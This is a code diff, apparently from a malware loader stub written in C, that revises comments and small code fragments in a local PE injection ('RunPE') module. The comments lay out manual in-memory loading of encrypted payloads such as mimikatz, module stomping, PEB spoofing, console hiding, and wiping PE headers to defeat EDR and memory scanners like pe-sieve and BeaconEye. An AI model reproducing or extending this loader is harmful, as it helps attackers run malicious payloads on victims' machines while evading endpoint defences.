@@ -6,14 +6,14 @@
  *  Instead of Process Hollowing (which requires an external host and is
  *  prone to initialization errors), we use Local PE Injection:
  *
- *  1. NtAllocateVirtualMemory – allocate RW in OWN process
+ *  1. NtAllocateVirtualMemory — allocate RW in OWN process
  *  2. Copy PE headers and sections
- *  3. FixImportAddressTable  – manually resolve imports
- *  4. FixBaseRelocations      – relocations (if new address != ImageBase)
- *  5. FixMemPermissions       – set correct per-section memory protection
- *  6. RtlAddFunctionTable     – register x64 SEH exceptions (CRITICAL!)
- *  7. NtFlushInstructionCache – clear instruction cache
- *  8. Direct EntryPoint call in the same process
+ *  3. FixBaseRelocations      — relocations (if new address != ImageBase)
+ *  4. FixImportAddressTable  — manually resolve imports
+ *  5. FixMemPermissions       — set per-section memory protection
+ *  6. RtlAddFunctionTable     — register x64 SEH exceptions (CRITICAL!)
+ *  7. NtFlushInstructionCache — clear instruction cache
+ *  8. TLS callbacks, PEB ImageBaseAddress, then EntryPoint/DllMain/export
  *
  *  OPSEC: No VirtualAllocEx / WriteProcessMemory / CreateRemoteThread
  * ==========================================================================
@@ -427,8 +427,9 @@ static BOOL FixBaseRelocations(PBYTE pPeBase, PIMAGE_NT_HEADERS pNtHdrs) {
 /* ============================================================
  *  FixMemPermissions
  *
- *  Sets correct memory page protections per PE section.
- *  CRITICAL: .text must be RX (not RWX!) for OPSEC.
+ *  Sets memory protections from each section's characteristics.
+ *  Normal .text becomes RX; a section marked RWX is preserved as RWX (this
+ *  function does not enforce W^X).
  * ============================================================ */
 static BOOL FixMemPermissions(PBYTE pPeBase, PIMAGE_NT_HEADERS pNtHdrs) {
     PIMAGE_SECTION_HEADER pSec = IMAGE_FIRST_SECTION(pNtHdrs);
@@ -534,7 +535,9 @@ static DWORD RunPE_ValidatePe(PBYTE pPeFile, DWORD peFileSize) {
 /* ============================================================
  *  RunPE_SetupConsole — console for CUI payloads (idempotent)
  *
- *  MUST run before anything loads a DLL into this process.  The pool DLLs used
+ *  Ideally runs before anything loads a DLL into this process; the Stub does so
+ *  only in the --show-console path, while the default path reaches this call
+ *  after Loader_DecryptExec.  The pool DLLs used
  *  for module stomping (mshtml/msi/dbghelp/…) depend on the legacy msvcrt.dll,
  *  whose _ioinit runs in DllMain on PROCESS_ATTACH and binds fd 0/1/2 to whatever
  *  GetStdHandle returns at that instant.  If no console exists yet, those fds are
@@ -544,8 +547,9 @@ static DWORD RunPE_ValidatePe(PBYTE pPeFile, DWORD peFileSize) {
  *  own entry point and never show the bug — mimikatz 2.2.0 links msvcrt and does.
  *
  *  Called from Stub.cpp before Loader_DecryptExec when OPSEC_FLAG_SHOW_CONSOLE is
- *  set, and from RunPE for the default hidden-console case.  No-op if a console
- *  is already attached.
+ *  set, and from RunPE for the default hidden-console case. If a console is
+ *  already attached it is not allocated again; SHOW_CONSOLE rebinds and shows
+ *  it, while the default path hides it.
  * ============================================================ */
 void RunPE_SetupConsole(DWORD opsecFlags) {
     HMODULE hK32 = GetModuleHandleH(g_Hash_kernel32);
@@ -792,7 +796,8 @@ DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed,
      * and ImagePathName/CommandLine are spoofed by Opsec_SpoofPeb; the payload
      * base is exposed through PEB->ImageBaseAddress. */
 
-    /* 12. Wipe PE headers from the mapped image (DLL payloads only).
+    /* 12. Wipe PE headers from the mapped image (DLL payloads only; deferred
+     * until after DllMain/export returns, below).
      *
      * Zeroing the MZ/PE headers defeats signature scans (pe-sieve, BeaconEye, Moneta)
      * that fingerprint reflectively-loaded modules by looking for "MZ" at the base.
@@ -844,9 +849,10 @@ DWORD RunPE(BYTE* pPeFile, DWORD peFileSize, DWORD exportHash, DWORD exportSeed,
         pMain();
     }
 
-	// We wipe the headers after EP execution to allow the payload to read them if needed during initialization, but remove them before 
-    // any postexp activity (threads, timers, etc.) can trigger EDR scans.  
-    // DLL payloads are more likely to have postex activity and are more likely to be caught by header scanners, so we wipe only DLLs. 
+	// Headers stay readable through DllMain/export initialisation, then DLL
+    // headers are wiped after those return. Threads/timers created during
+    // DllMain may already exist, so this is not strictly before all postex
+    // activity. EXE headers remain mapped for CRT startup.
     // EXE payloads often need their headers for CRT startup and are less likely to be scanned by EDRs, so we leave them intact.
     if (bIsDll) {
         /* Header pages remain PAGE_READWRITE (initial NtAllocateVirtualMemory
